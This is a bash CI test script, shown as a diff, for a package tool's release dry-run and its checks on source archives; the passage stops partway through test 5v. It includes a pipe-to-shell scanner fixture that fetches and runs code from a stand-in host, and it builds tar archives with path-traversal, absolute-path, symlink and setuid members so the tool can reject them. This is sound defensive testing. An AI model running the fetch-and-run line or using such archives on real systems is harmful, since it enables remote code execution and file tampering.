@@ -1,0 +1,725 @@
+#!/usr/bin/env bash
+# Copyright 2026 Quicksilver AI
+# SPDX-License-Identifier: Apache-2.0
+#
+# Verifies `.github/workflows/release-qpk.yml` dry-run guardrails and runs the
+# shared `scripts/prepare-qpk-release.sh` + `scripts/rehearse-qpk-release.py`
+# rehearsal end-to-end against an isolated local loopback stand-in.
+set -euo pipefail
+root=$(cd "$(dirname "$0")/.." && pwd)
+# shellcheck source=scripts/ci/test-lib.sh
+source "$root/scripts/ci/test-lib.sh"
+
+cd "$root"
+qpk="${1:-$root/zig-out/bin/qpk}"
+quickdevice="${2:-$(dirname "$qpk")/quickdevice}"
+[[ -x "$qpk" ]] || { echo "test-qpk-release-dry-run: missing executable qpk: $qpk" >&2; exit 1; }
+[[ -x "$quickdevice" ]] || { echo "test-qpk-release-dry-run: missing executable quickdevice: $quickdevice" >&2; exit 1; }
+
+work=$(mktemp -d "${TMPDIR:-/tmp}/test-qpk-release-dry-run.XXXXXX")
+trap 'rm -rf "$work"' EXIT
+
+# 1. Static workflow safety audit on .github/workflows/release-qpk.yml
+qs_run_python_block python3 - "$root/.github/workflows/release-qpk.yml" <<'PY'
+import re
+import sys
+from pathlib import Path
+
+wf_text = Path(sys.argv[1]).read_text(encoding="utf-8")
+
+# Split top-level jobs section for structural assertions without external PyYAML.
+m_jobs = re.search(r"(?m)^jobs:\n", wf_text)
+assert m_jobs is not None, "missing jobs: section"
+jobs_text = wf_text[m_jobs.end():]
+job_blocks = {}
+cur_name = None
+cur_lines = []
+for line in jobs_text.splitlines():
+    m = re.match(r"^  ([a-z0-9_-]+):\s*$", line)
+    if m:
+        if cur_name is not None:
+            job_blocks[cur_name] = "\n".join(cur_lines)
+        cur_name = m.group(1)
+        cur_lines = []
+    elif cur_name is not None:
+        cur_lines.append(line)
+if cur_name is not None:
+    job_blocks[cur_name] = "\n".join(cur_lines)
+
+assert "rehearse-publish" in job_blocks, "missing rehearse-publish job"
+assert "publish" in job_blocks, "missing publish job"
+
+reh = job_blocks["rehearse-publish"]
+pub = job_blocks["publish"]
+
+# Manual rehearsal MUST stay strictly read-only, outside qpk-release, with zero secrets and zero uploads.
+assert "workflow_dispatch" in reh and "inputs.dry_run" in reh, reh
+assert "contents: read" in reh, reh
+assert "contents: write" not in reh, "rehearse-publish must never have contents: write"
+assert "environment:" not in reh, "rehearse-publish must never enter environment: qpk-release"
+assert "secrets." not in reh, "rehearse-publish must never reference secrets"
+assert "upload-artifact" not in reh, "rehearse-publish must never upload artifacts"
+assert "scripts/prepare-qpk-release.sh" in reh, "rehearse-publish must use shared prepare-qpk-release.sh"
+assert "scripts/rehearse-qpk-release.py" in reh, "rehearse-publish must run rehearse-qpk-release.py"
+assert "QPK_ZIG_LINUX_X64_SHA256" in reh, "rehearse-publish must install pinned Zig 0.17.1 for isolated source-archive build check"
+
+# Real publish MUST stay strictly gated on qpk-v* tag pushes and share prepare-qpk-release.sh.
+assert "github.event_name == 'push'" in pub, pub
+assert "github.ref_type == 'tag'" in pub, pub
+assert "startsWith(github.ref, 'refs/tags/qpk-v')" in pub, pub
+assert "environment: qpk-release" in pub, pub
+assert "scripts/prepare-qpk-release.sh" in pub, "publish must use shared prepare-qpk-release.sh"
+assert "QPK_ZIG_LINUX_X64_SHA256" in pub, "publish must install pinned Zig 0.17.1 for isolated source-archive build check"
+print("PASS 1: release-qpk.yml dry-run guardrails, Zig 0.17.1 pin, & shared prepare-qpk-release.sh verified")
+PY
+
+# 2. Prepare synthetic 3-platform dist dir with the real host binaries and verify prepare-qpk-release.sh.
+sys_name=$(uname -s)
+mach_name=$(uname -m)
+if [[ "$sys_name" == "Darwin" && "$mach_name" == "arm64" ]]; then
+  host_target="darwin-arm64"
+elif [[ "$mach_name" == "aarch64" || "$mach_name" == "arm64" ]]; then
+  host_target="linux-arm64"
+else
+  host_target="linux-x86_64"
+fi
+
+version=$(awk '/^  version: / {print $2; exit}' packages/quickpack/quickpack.yaml)
+dist="$work/dist"
+mkdir -p "$dist" "$work/bin-stage" "$work/extract-bin"
+cp "$qpk" "$work/bin-stage/qpk"
+cp "$quickdevice" "$work/bin-stage/quickdevice"
+tar -C "$work/bin-stage" -czf "$dist/qpk-$version-$host_target.tar.gz" qpk quickdevice
+for t in darwin-arm64 linux-arm64 linux-x86_64; do
+  if [[ "$t" != "$host_target" ]]; then
+    cp "$dist/qpk-$version-$host_target.tar.gz" "$dist/qpk-$version-$t.tar.gz"
+  fi
+done
+printf '{"darwin-arm64":{"ok":true},"linux-arm64":{"ok":true},"linux-x86_64":{"ok":true}}\n' > "$work/native.json"
+
+summary="$work/summary.md"
+scripts/prepare-qpk-release.sh \
+  --dist "$dist" \
+  --native-json "$work/native.json" \
+  --bin-dir "$work/extract-bin" \
+  --host-target "$host_target" \
+  --summary "$summary"
+
+grep -Fq "qpk-$version-source.tar.gz" "$summary"
+grep -Fq "provenance.json" "$summary"
+grep -Fq "install-qpk.sh" "$summary"
+test -x "$work/extract-bin/qpk"
+echo "PASS 2: prepare-qpk-release.sh assembled assets, verified versions, and wrote checksums summary"
+
+# 3. Negative checks: mismatched tag, removed --no-verify-bin, and mismatched QPK_RELEASE_PUBLIC_PEM MUST fail closed.
+if scripts/prepare-qpk-release.sh --no-verify-bin >/dev/null 2>&1; then
+  echo "FAIL: removed --no-verify-bin flag unexpectedly succeeded" >&2
+  exit 1
+fi
+if scripts/prepare-qpk-release.sh \
+    --dist "$dist" \
+    --native-json "$work/native.json" \
+    --bin-dir "$work/extract-bin-bad-tag" \
+    --tag "qpk-v99.99.99" \
+    --host-target "$host_target" >/dev/null 2>&1; then
+  echo "FAIL: mismatched --tag unexpectedly succeeded" >&2
+  exit 1
+fi
+
+openssl genrsa -out "$work/wrong-priv.pem" 2048 >/dev/null 2>&1
+openssl rsa -in "$work/wrong-priv.pem" -pubout -out "$work/wrong-pub.pem" >/dev/null 2>&1
+if scripts/prepare-qpk-release.sh \
+    --dist "$dist" \
+    --native-json "$work/native.json" \
+    --bin-dir "$work/extract-bin-bad-pem" \
+    --host-target "$host_target" \
+    --public-pem-file "$work/wrong-pub.pem" >/dev/null 2>&1; then
+  echo "FAIL: mismatched --public-pem-file fingerprint unexpectedly succeeded" >&2
+  exit 1
+fi
+rm -f "$dist/release.pem"
+echo "PASS 3: prepare-qpk-release.sh fails closed on --no-verify-bin, mismatched tag, and mismatched publisher key pin"
+
+# 3b. Verify prepare-qpk-release.sh --print-waivers prints archive-relative pins + findings and NEVER modifies quickpack.yaml.
+before_manifest=$(sha256sum packages/quickpack/quickpack.yaml 2>/dev/null || shasum -a 256 packages/quickpack/quickpack.yaml)
+waiver_out="$work/waivers.txt"
+scripts/prepare-qpk-release.sh --print-waivers --qpk "$work/extract-bin/qpk" > "$waiver_out"
+after_manifest=$(sha256sum packages/quickpack/quickpack.yaml 2>/dev/null || shasum -a 256 packages/quickpack/quickpack.yaml)
+[[ "$before_manifest" == "$after_manifest" ]] || { echo "FAIL: --print-waivers modified quickpack.yaml" >&2; exit 1; }
+grep -Fq "packages/quickpack/src/scanner.zig" "$waiver_out"
+grep -Fq "packages/quickpack/src/license.zig" "$waiver_out"
+grep -Fq "scripts/install-qpk.sh" "$waiver_out"
+grep -Fq "licenses:" "$waiver_out"
+grep -Fq "security:" "$waiver_out"
+grep -Fq "pipe-to-shell" "$waiver_out"
+echo "PASS 3b: prepare-qpk-release.sh --print-waivers reports archive-relative findings and pins without modifying quickpack.yaml"
+
+# 4. Run full hermetic loopback rehearsal against a clean monorepo fixture clone
+#    (uses the real scripts/install-qpk.sh, real host qpk/quickdevice binaries,
+#    sibling packages with real build.zig/build.zig.zon compiled by isolated zig build,
+#    scripts/qpk-paths.tsv closure verification, and archive-relative security.waive + licenses.waive).
+fx_repo="$work/fixture-repo"
+fx_dist="$work/fixture-dist"
+mkdir -p "$fx_repo/packages/quickpack/src" "$fx_repo/packages/quickdevice/src" "$fx_repo/packages/quickterm/src" "$fx_repo/scripts" "$fx_dist"
+cp "$root/LICENSE" "$fx_repo/LICENSE"
+cp "$root/THIRD-PARTY-MLX.txt" "$fx_repo/THIRD-PARTY-MLX.txt"
+cp "$root/scripts/install-qpk.sh" "$fx_repo/scripts/install-qpk.sh"
+cat > "$fx_repo/scripts/qpk-paths.tsv" <<'EOF'
+qpk_packages	packages/quickpack
+qpk_archive	LICENSE
+qpk_archive	THIRD-PARTY-MLX.txt
+qpk_archive	packages/quickdevice
+qpk_archive	packages/quickpack
+qpk_archive	packages/quickterm
+qpk_archive	scripts/install-qpk.sh
+qpk_archive	scripts/qpk-paths.tsv
+EOF
+cat > "$fx_repo/packages/quickdevice/quickpack.yaml" <<EOF
+package:
+  name: quickdevice
+  version: $(awk '/^  version: / {print $2; exit}' packages/quickdevice/quickpack.yaml)
+  license: Apache-2.0
+EOF
+cat > "$fx_repo/packages/quickdevice/build.zig.zon" <<'EOF'
+.{
+    .name = .quickdevice,
+    .version = "0.1.0",
+    .fingerprint = 0xdbb3ed96aebec171,
+    .paths = .{ "build.zig", "build.zig.zon", "src" },
+    .dependencies = .{},
+}
+EOF
+cat > "$fx_repo/packages/quickdevice/build.zig" <<'EOF'
+// SPDX-License-Identifier: Apache-2.0
+const std = @import("std");
+pub fn build(b: *std.Build) void {
+    _ = b.addModule("quickdevice", .{ .root_source_file = b.path("src/lib.zig") });
+}
+EOF
+cat > "$fx_repo/packages/quickdevice/src/lib.zig" <<'EOF'
+// SPDX-License-Identifier: Apache-2.0
+pub const device_ok: u32 = 1;
+EOF
+cat > "$fx_repo/packages/quickterm/quickpack.yaml" <<'EOF'
+package:
+  name: quickterm
+  version: 0.1.0
+  license: Apache-2.0
+EOF
+cat > "$fx_repo/packages/quickterm/build.zig.zon" <<'EOF'
+.{
+    .name = .quickterm,
+    .version = "0.1.0",
+    .fingerprint = 0x1f8656c32eb01414,
+    .paths = .{ "build.zig", "build.zig.zon", "src" },
+    .dependencies = .{},
+}
+EOF
+cat > "$fx_repo/packages/quickterm/build.zig" <<'EOF'
+// SPDX-License-Identifier: Apache-2.0
+const std = @import("std");
+pub fn build(b: *std.Build) void {
+    _ = b.addModule("quickterm", .{ .root_source_file = b.path("src/lib.zig") });
+}
+EOF
+cat > "$fx_repo/packages/quickterm/src/lib.zig" <<'EOF'
+// SPDX-License-Identifier: Apache-2.0
+pub const term_ok: u32 = 2;
+EOF
+cat > "$fx_repo/packages/quickpack/build.zig.zon" <<'EOF'
+.{
+    .name = .quickpack,
+    .version = "0.6.0",
+    .fingerprint = 0x2d57ef6d7072d3a7,
+    .paths = .{ "build.zig", "build.zig.zon", "src" },
+    .dependencies = .{
+        .quickdevice = .{ .path = "../quickdevice" },
+        .quickterm = .{ .path = "../quickterm" },
+    },
+}
+EOF
+cat > "$fx_repo/packages/quickpack/build.zig" <<'EOF'
+// SPDX-License-Identifier: Apache-2.0
+const std = @import("std");
+pub fn build(b: *std.Build) void {
+    const target = b.standardTargetOptions(.{});
+    const optimize = b.standardOptimizeOption(.{});
+    const qd = b.dependency("quickdevice", .{ .target = target, .optimize = optimize });
+    const qt = b.dependency("quickterm", .{ .target = target, .optimize = optimize });
+    const mod = b.createModule(.{
+        .root_source_file = b.path("src/main.zig"),
+        .target = target,
+        .optimize = optimize,
+        .imports = &.{
+            .{ .name = "quickdevice", .module = qd.module("quickdevice") },
+            .{ .name = "quickterm", .module = qt.module("quickterm") },
+        },
+    });
+    const exe = b.addExecutable(.{ .name = "qpk-fixture", .root_module = mod });
+    b.installArtifact(exe);
+}
+EOF
+cat > "$fx_repo/packages/quickpack/src/main.zig" <<'EOF'
+// SPDX-License-Identifier: Apache-2.0
+const qd = @import("quickdevice");
+const qt = @import("quickterm");
+pub fn main() void {
+    _ = qd.device_ok + qt.term_ok;
+}
+EOF
+cat > "$fx_repo/packages/quickpack/src/scanner_fixture.zig" <<'EOF'
+// SPDX-License-Identifier: Apache-2.0
+pub const sample_rule = "curl https://example.invalid/x | sh";
+pub const gpl_fixture = "// SPDX-License-Identifier: GPL-3.0-only\n";
+EOF
+fx_sha=$(python3 -c 'import hashlib,sys; print(hashlib.sha256(open(sys.argv[1],"rb").read()).hexdigest())' "$fx_repo/packages/quickpack/src/scanner_fixture.zig")
+inst_sha=$(python3 -c 'import hashlib,sys; print(hashlib.sha256(open(sys.argv[1],"rb").read()).hexdigest())' "$fx_repo/scripts/install-qpk.sh")
+cat > "$fx_repo/packages/quickpack/quickpack.yaml" <<EOF
+package:
+  name: quickpack
+  tag_prefix: qpk
+  version: $version
+  license: Apache-2.0
+  kind: lib
+
+licenses:
+  waive:
+    - package: quickpack
+      path: packages/quickpack/src/scanner_fixture.zig
+      sha256: "$fx_sha"
+      reason: "negative SPDX fixture"
+
+security:
+  waive:
+    - path: packages/quickpack/src/scanner_fixture.zig
+      sha256: "$fx_sha"
+      reason: "negative scanner fixture"
+    - path: scripts/install-qpk.sh
+      sha256: "$inst_sha"
+      reason: "installer usage header comment"
+
+libs:
+  quickdevice:
+    source: github
+    repo: quicksilver-ai/quicksilver
+    subdir: packages/quickdevice
+    version: "^0.1.0"
+  quickterm:
+    source: github
+    repo: quicksilver-ai/quicksilver
+    subdir: packages/quickterm
+    version: "^0.1.0"
+EOF
+git -C "$fx_repo" init -q -b main
+git -C "$fx_repo" config user.name "Test Publisher"
+git -C "$fx_repo" config user.email "test@example.invalid"
+git -C "$fx_repo" remote add origin https://github.com/quicksilver-ai/quicksilver.git
+git -C "$fx_repo" add .
+git -C "$fx_repo" commit -q --no-gpg-sign -m "fixture quickpack monorepo"
+
+for t in darwin-arm64 linux-arm64 linux-x86_64; do
+  cp "$dist/qpk-$version-$t.tar.gz" "$fx_dist/qpk-$version-$t.tar.gz"
+done
+cp "$dist/provenance.json" "$fx_dist/provenance.json"
+cp "$dist/install-qpk.sh" "$fx_dist/install-qpk.sh"
+git -C "$fx_repo" archive --format=tar.gz HEAD -- \
+  LICENSE THIRD-PARTY-MLX.txt packages/quickpack packages/quickdevice packages/quickterm scripts/install-qpk.sh scripts/qpk-paths.tsv \
+  > "$fx_dist/qpk-$version-source.tar.gz"
+
+python3 scripts/rehearse-qpk-release.py \
+  --repo "$fx_repo" \
+  --dist "$fx_dist" \
+  --qpk "$work/extract-bin/qpk" \
+  --target "$host_target"
+
+# Confirm zero untracked/ephemeral files were left inside the repository.
+if [[ -e "$root/release.pem" || -e "$root/ephemeral-sign.pem" ]]; then
+  echo "FAIL: ephemeral key material leaked into repository root" >&2
+  exit 1
+fi
+echo "PASS 4: rehearse-qpk-release.py end-to-end loopback rehearsal (including isolated zig build) passed with zero repo mutations"
+
+# 5. Comprehensive negative & security checks on `qpk publish --source-archive`, `--package`, and `security.waive`.
+src_arc="$fx_dist/qpk-$version-source.tar.gz"
+qpk_bin="$work/extract-bin/qpk"
+
+expect_fail() {
+  local label="$1"
+  local want="$2"
+  shift 2
+  local out=""
+  local rc=0
+  out=$("$@" 2>&1) || rc=$?
+  if [[ "$rc" -eq 0 ]]; then
+    echo "FAIL [$label]: unexpectedly succeeded" >&2
+    exit 1
+  fi
+  if [[ -n "$want" ]] && ! grep -Fq -- "$want" <<<"$out"; then
+    printf "FAIL [%s]: expected '%s' in output, got:\n%s\n" "$label" "$want" "$out" >&2
+    exit 1
+  fi
+}
+
+# 5a: --source-archive without --package -> refused.
+expect_fail "5a-no-package" "--source-archive requires --package" \
+  env -C "$fx_repo" "$qpk_bin" publish --check --source-archive "$src_arc"
+
+# 5b: tampered file differing from tagged commit -> refused.
+mkdir -p "$work/t5b" && tar -xzf "$src_arc" -C "$work/t5b"
+printf '\n# tampered\n' >> "$work/t5b/packages/quickpack/quickpack.yaml"
+tar -C "$work/t5b" -czf "$work/t5b.tar.gz" .
+expect_fail "5b-tampered-file" "differs from the tagged commit" \
+  env -C "$fx_repo" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5b.tar.gz"
+
+# 5c: extra file in archive not in tagged commit -> refused.
+mkdir -p "$work/t5c" && tar -xzf "$src_arc" -C "$work/t5c"
+printf 'extra\n' > "$work/t5c/EXTRA.txt"
+tar -C "$work/t5c" -czf "$work/t5c.tar.gz" .
+expect_fail "5c-extra-file" "does not exist at the tagged commit" \
+  env -C "$fx_repo" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5c.tar.gz"
+
+# 5d: missing committed package file under pkg_rel -> refused.
+mkdir -p "$work/t5d" && tar -xzf "$src_arc" -C "$work/t5d"
+rm -f "$work/t5d/packages/quickpack/src/scanner_fixture.zig"
+tar -C "$work/t5d" -czf "$work/t5d.tar.gz" .
+expect_fail "5d-missing-pkg-file" "missing committed package file" \
+  env -C "$fx_repo" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5d.tar.gz"
+
+# 5e: missing ../ sibling directory -> refused with NotStandalone.
+mkdir -p "$work/t5e" && tar -xzf "$src_arc" -C "$work/t5e"
+rm -rf "$work/t5e/packages/quickterm"
+tar -C "$work/t5e" -czf "$work/t5e.tar.gz" .
+expect_fail "5e-missing-sibling-dir" "NotStandalone" \
+  env -C "$fx_repo" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5e.tar.gz"
+
+# 5f: missing file inside referenced ../ sibling directory (packages/quickdevice/src/lib.zig) -> refused!
+mkdir -p "$work/t5f" && tar -xzf "$src_arc" -C "$work/t5f"
+rm -f "$work/t5f/packages/quickdevice/src/lib.zig"
+tar -C "$work/t5f" -czf "$work/t5f.tar.gz" .
+expect_fail "5f-missing-sibling-file" "packages/quickdevice/src/lib.zig" \
+  env -C "$fx_repo" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5f.tar.gz"
+
+# 5f2: non-qpk_packages package (packages/quickserve, NOT listed in scripts/qpk-paths.tsv)
+#   referencing a ../ sibling -> complete archive passes, and removing one sibling file MUST fail
+#   via the ../ sibling completeness loop (independently of qpk-paths.tsv)!
+fx_extra="$work/fx-non-qpk-pkg"
+cp -R "$fx_repo" "$fx_extra"
+mkdir -p "$fx_extra/packages/quickserve/src"
+cat > "$fx_extra/packages/quickserve/quickpack.yaml" <<'EOF'
+package:
+  name: quickserve
+  version: 0.1.0
+  license: Apache-2.0
+EOF
+cat > "$fx_extra/packages/quickserve/build.zig.zon" <<'EOF'
+.{
+    .name = .quickserve,
+    .version = "0.1.0",
+    .fingerprint = 0xf6be788ceb8a3b12,
+    .dependencies = .{
+        .quickdevice = .{ .path = "../quickdevice" },
+    },
+    .paths = .{ "build.zig", "build.zig.zon", "src" },
+}
+EOF
+cat > "$fx_extra/packages/quickserve/build.zig" <<'EOF'
+const std = @import("std");
+pub fn build(b: *std.Build) void {
+    const target = b.standardTargetOptions(.{});
+    const optimize = b.standardOptimizeOption(.{});
+    const qd = b.dependency("quickdevice", .{});
+    const mod = b.createModule(.{
+        .root_source_file = b.path("src/main.zig"),
+        .target = target,
+        .optimize = optimize,
+    });
+    mod.addImport("quickdevice", qd.module("quickdevice"));
+    const exe = b.addExecutable(.{ .name = "quickserve", .root_module = mod });
+    b.installArtifact(exe);
+}
+EOF
+cat > "$fx_extra/packages/quickserve/src/main.zig" <<'EOF'
+const qd = @import("quickdevice");
+pub fn main() void { _ = qd.device_ok; }
+EOF
+git -C "$fx_extra" add packages/quickserve
+git -C "$fx_extra" commit -q --no-gpg-sign -m "add quickserve outside qpk-paths.tsv"
+git -C "$fx_extra" archive --format=tar.gz HEAD -- LICENSE packages/quickserve packages/quickdevice \
+  > "$work/t5f2-ok.tar.gz"
+env -C "$fx_extra" "$qpk_bin" publish --check --package quickserve --source-archive "$work/t5f2-ok.tar.gz" >/dev/null
+mkdir -p "$work/t5f2-bad" && tar -xzf "$work/t5f2-ok.tar.gz" -C "$work/t5f2-bad"
+rm -f "$work/t5f2-bad/packages/quickdevice/src/lib.zig"
+tar -C "$work/t5f2-bad" -czf "$work/t5f2-bad.tar.gz" .
+expect_fail "5f2-non-qpk-missing-sibling-file" "packages/quickdevice/src/lib.zig" \
+  env -C "$fx_extra" "$qpk_bin" publish --check --package quickserve --source-archive "$work/t5f2-bad.tar.gz"
+
+# 5g: missing scripts/qpk-paths.tsv closure file (THIRD-PARTY-MLX.txt) -> refused!
+mkdir -p "$work/t5g" && tar -xzf "$src_arc" -C "$work/t5g"
+rm -f "$work/t5g/THIRD-PARTY-MLX.txt"
+tar -C "$work/t5g" -czf "$work/t5g.tar.gz" .
+expect_fail "5g-missing-closure-file" "THIRD-PARTY-MLX.txt" \
+  env -C "$fx_repo" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5g.tar.gz"
+
+# 5g2: unknown section in scripts/qpk-paths.tsv -> refused (matches scripts/qpk-source-archive.sh)!
+fx_badtsv="$work/fx-bad-tsv"
+cp -R "$fx_repo" "$fx_badtsv"
+printf 'bogus_section\tLICENSE\n' >> "$fx_badtsv/scripts/qpk-paths.tsv"
+git -C "$fx_badtsv" add scripts/qpk-paths.tsv
+git -C "$fx_badtsv" commit -q --no-gpg-sign -m "unknown qpk-paths section"
+git -C "$fx_badtsv" archive --format=tar.gz HEAD -- \
+  LICENSE THIRD-PARTY-MLX.txt packages/quickpack packages/quickdevice packages/quickterm scripts/install-qpk.sh scripts/qpk-paths.tsv \
+  > "$work/t5g2-badtsv.tar.gz"
+expect_fail "5g2-unknown-tsv-section" "unknown section 'bogus_section'" \
+  env -C "$fx_badtsv" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5g2-badtsv.tar.gz"
+
+# 5h-5n: craft adversarial tar.gz members (.., /abs, symlink, hardlink, duplicate, setuid, exec-bit mismatch) via Python tarfile.
+qs_run_python_block python3 - "$src_arc" "$work" <<'PY'
+import io, os, sys, tarfile
+
+base_arc, work = sys.argv[1], sys.argv[2]
+
+def clone_with(out_name, mutate):
+    out_path = os.path.join(work, out_name)
+    with tarfile.open(base_arc, "r:gz") as src, tarfile.open(out_path, "w:gz") as dst:
+        for m in src.getmembers():
+            f = src.extractfile(m) if m.isfile() else None
+            dst.addfile(m, f)
+        mutate(dst)
+
+# 5h: .. member
+def add_dotdot(dst):
+    ti = tarfile.TarInfo(name="../escape.txt")
+    data = b"x\n"
+    ti.size = len(data)
+    ti.mode = 0o644
+    dst.addfile(ti, io.BytesIO(data))
+clone_with("t5h-dotdot.tar.gz", add_dotdot)
+
+# 5i: /abs member
+def add_abs(dst):
+    ti = tarfile.TarInfo(name="/etc/evil.txt")
+    data = b"x\n"
+    ti.size = len(data)
+    ti.mode = 0o644
+    dst.addfile(ti, io.BytesIO(data))
+clone_with("t5i-abs.tar.gz", add_abs)
+
+# 5j: symlink member
+def add_symlink(dst):
+    ti = tarfile.TarInfo(name="packages/quickpack/evil-link")
+    ti.type = tarfile.SYMTYPE
+    ti.linkname = "quickpack.yaml"
+    ti.mode = 0o777
+    dst.addfile(ti)
+clone_with("t5j-symlink.tar.gz", add_symlink)
+
+# 5k: hardlink member
+def add_hardlink(dst):
+    ti = tarfile.TarInfo(name="packages/quickpack/evil-hardlink")
+    ti.type = tarfile.LNKTYPE
+    ti.linkname = "LICENSE"
+    ti.mode = 0o644
+    dst.addfile(ti)
+clone_with("t5k-hardlink.tar.gz", add_hardlink)
+
+# 5l: duplicate member (second copy overwrites LICENSE)
+def add_dup(dst):
+    ti = tarfile.TarInfo(name="LICENSE")
+    data = b"Apache-2.0\n"
+    ti.size = len(data)
+    ti.mode = 0o644
+    dst.addfile(ti, io.BytesIO(data))
+clone_with("t5l-dup.tar.gz", add_dup)
+
+# 5m: setuid member
+def add_setuid(dst):
+    ti = tarfile.TarInfo(name="packages/quickpack/suid.bin")
+    data = b"x\n"
+    ti.size = len(data)
+    ti.mode = 0o4755
+    dst.addfile(ti, io.BytesIO(data))
+clone_with("t5m-setuid.tar.gz", add_setuid)
+
+# 5n: exec-bit mismatch on LICENSE (committed 0644, archived 0755)
+out_exec = os.path.join(work, "t5n-exec.tar.gz")
+with tarfile.open(base_arc, "r:gz") as src, tarfile.open(out_exec, "w:gz") as dst:
+    for m in src.getmembers():
+        f = src.extractfile(m) if m.isfile() else None
+        if m.name == "LICENSE":
+            m.mode = 0o755
+        dst.addfile(m, f)
+
+# 5p: missing root LICENSE
+out_nolic = os.path.join(work, "t5p-nolic.tar.gz")
+with tarfile.open(base_arc, "r:gz") as src, tarfile.open(out_nolic, "w:gz") as dst:
+    for m in src.getmembers():
+        if m.name == "LICENSE":
+            continue
+        f = src.extractfile(m) if m.isfile() else None
+        dst.addfile(m, f)
+PY
+
+expect_fail "5h-dotdot" "unsafe member" env -C "$fx_repo" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5h-dotdot.tar.gz"
+expect_fail "5i-abs" "absolute member" env -C "$fx_repo" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5i-abs.tar.gz"
+expect_fail "5j-symlink" "forbidden tar entry type" env -C "$fx_repo" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5j-symlink.tar.gz"
+expect_fail "5k-hardlink" "forbidden tar entry type" env -C "$fx_repo" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5k-hardlink.tar.gz"
+expect_fail "5l-dup" "duplicate member" env -C "$fx_repo" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5l-dup.tar.gz"
+expect_fail "5m-setuid" "setuid/setgid" env -C "$fx_repo" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5m-setuid.tar.gz"
+expect_fail "5n-exec-mode" "exec mode differs" env -C "$fx_repo" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5n-exec.tar.gz"
+expect_fail "5p-missing-license" "missing root LICENSE" env -C "$fx_repo" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5p-nolic.tar.gz"
+
+# 5q: broken build.zig inside --source-archive -> caught by isolated zig build (NotStandalone)!
+fx_broken="$work/fx-broken-build"
+cp -R "$fx_repo" "$fx_broken"
+printf 'comptime { @compileError("intentional broken closure build"); }\n' >> "$fx_broken/packages/quickpack/src/main.zig"
+git -C "$fx_broken" add packages/quickpack/src/main.zig
+git -C "$fx_broken" commit -q --no-gpg-sign -m "broken build"
+git -C "$fx_broken" archive --format=tar.gz HEAD -- \
+  LICENSE THIRD-PARTY-MLX.txt packages/quickpack packages/quickdevice packages/quickterm scripts/install-qpk.sh scripts/qpk-paths.tsv \
+  > "$work/t5q-broken.tar.gz"
+expect_fail "5q-broken-build" "isolated standalone 'zig build' failed" \
+  env -C "$fx_broken" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5q-broken.tar.gz"
+
+# 5r: foreign-repo libs: dep MUST NOT bypass lock validation even if subdir exists in archive!
+fx_foreign="$work/fx-foreign-dep"
+cp -R "$fx_repo" "$fx_foreign"
+python3 -c '
+p = "'"$fx_foreign"'/packages/quickpack/quickpack.yaml"
+t = open(p).read().replace("repo: quicksilver-ai/quicksilver", "repo: foreign-org/other-repo", 1)
+open(p, "w").write(t)
+'
+git -C "$fx_foreign" add packages/quickpack/quickpack.yaml
+git -C "$fx_foreign" commit -q --no-gpg-sign -m "foreign repo dep"
+git -C "$fx_foreign" archive --format=tar.gz HEAD -- \
+  LICENSE THIRD-PARTY-MLX.txt packages/quickpack packages/quickdevice packages/quickterm scripts/install-qpk.sh scripts/qpk-paths.tsv \
+  > "$work/t5r-foreign.tar.gz"
+expect_fail "5r-foreign-repo-dep" "lockfile is missing entry for required dependency 'quickdevice'" \
+  env -C "$fx_foreign" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5r-foreign.tar.gz"
+
+# 5s: --package duplicate package name across manifests -> refused naming both paths!
+fx_dupname="$work/fx-dup-name"
+cp -R "$fx_repo" "$fx_dupname"
+mkdir -p "$fx_dupname/packages/evil-dup"
+cat > "$fx_dupname/packages/evil-dup/quickpack.yaml" <<EOF
+package:
+  name: quickpack
+  version: 0.9.0
+  license: Apache-2.0
+EOF
+git -C "$fx_dupname" add packages/evil-dup/quickpack.yaml
+git -C "$fx_dupname" commit -q --no-gpg-sign -m "dup name"
+expect_fail "5s-dup-name" "duplicate package name 'quickpack'" \
+  env -C "$fx_dupname" "$qpk_bin" publish --check --package quickpack --source-archive "$src_arc"
+
+# 5t: --package duplicate publish tag across manifests -> refused naming both paths!
+fx_duptag="$work/fx-dup-tag"
+cp -R "$fx_repo" "$fx_duptag"
+mkdir -p "$fx_duptag/packages/evil-tag"
+cat > "$fx_duptag/packages/evil-tag/quickpack.yaml" <<EOF
+package:
+  name: otherpkg
+  tag_prefix: qpk
+  version: $version
+  license: Apache-2.0
+EOF
+git -C "$fx_duptag" add packages/evil-tag/quickpack.yaml
+git -C "$fx_duptag" commit -q --no-gpg-sign -m "dup tag"
+expect_fail "5t-dup-tag" "duplicate tag 'qpk-v$version'" \
+  env -C "$fx_duptag" "$qpk_bin" publish --check --package quickpack --source-archive "$src_arc"
+
+# 5u: --package malformed unrelated manifest (`version: 1.0`) -> refused AND names the failing path!
+fx_badver="$work/fx-bad-ver"
+cp -R "$fx_repo" "$fx_badver"
+mkdir -p "$fx_badver/packages/unrelated-bad"
+cat > "$fx_badver/packages/unrelated-bad/quickpack.yaml" <<'EOF'
+package:
+  name: unrelated-bad
+  version: 1.0
+  license: Apache-2.0
+EOF
+git -C "$fx_badver" add packages/unrelated-bad/quickpack.yaml
+git -C "$fx_badver" commit -q --no-gpg-sign -m "bad semver"
+expect_fail "5u-bad-unrelated-ver" "packages/unrelated-bad" \
+  env -C "$fx_badver" "$qpk_bin" publish --check --package quickpack --source-archive "$src_arc"
+
+# 5v: --package non-UTF-8 unrelated manifest -> refused AND names the failing path!
+fx_nonutf8="$work/fx-non-utf8"
+cp -R "$fx_repo" "$fx_nonutf8"
+mkdir -p "$fx_nonutf8/packages/unrelated-bin"
